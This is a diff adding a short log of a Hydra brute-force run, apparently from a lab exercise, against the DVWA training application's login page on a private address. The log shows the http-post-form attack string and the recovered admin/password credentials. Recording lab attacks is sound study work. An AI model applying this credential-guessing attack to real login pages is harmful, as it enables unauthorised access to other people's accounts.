@@ -1,0 +1,8 @@
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-11-11 13:44:50
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 16 login tries (l:4/p:4), ~1 try per task
+[DATA] attacking http-post-form://192.168.56.102:80/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed
+[80][http-post-form] host: 192.168.56.102   misc: /dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed   login: admin   password: password
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-11 13:44:53
